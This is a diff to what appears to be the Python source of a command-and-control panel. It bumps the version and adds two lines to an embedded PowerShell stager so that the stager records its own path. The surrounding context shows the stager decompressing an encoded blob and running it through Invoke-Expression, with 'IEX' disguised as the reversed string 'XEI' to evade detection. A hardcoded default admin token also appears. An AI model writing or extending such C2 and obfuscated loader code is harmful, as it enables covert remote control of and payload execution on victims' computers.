@@ -17,7 +17,7 @@ from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
 from socketserver import StreamRequestHandler, ThreadingTCPServer
 from urllib.parse import parse_qs, unquote, urlparse
 
-VERSION = "2.5.0"
+VERSION = "2.5.1"
 START_TIME = time.time()
 TOKEN = os.environ.get("PANEL_TOKEN", "wta-admin-8443")
 C2_HOST = os.environ.get("C2_HOST", "0.0.0.0")
@@ -179,6 +179,8 @@ $gz = New-Object IO.Compression.GzipStream($ms, [IO.Compression.CompressionMode]
 $sr = New-Object IO.StreamReader($gz)
 $s = $sr.ReadToEnd()
 $sr.Dispose(); $gz.Dispose(); $ms.Dispose()
+$env:WTA_SELF = $MyInvocation.MyCommand.Path
+if (-not $env:WTA_SELF) { $env:WTA_SELF = $PSCommandPath }
 $env:WTA = "XEI"[-1..-3] -join ""
 & ([Environment]::GetEnvironmentVariable("WTA")) $s
 """ % (blob, key)
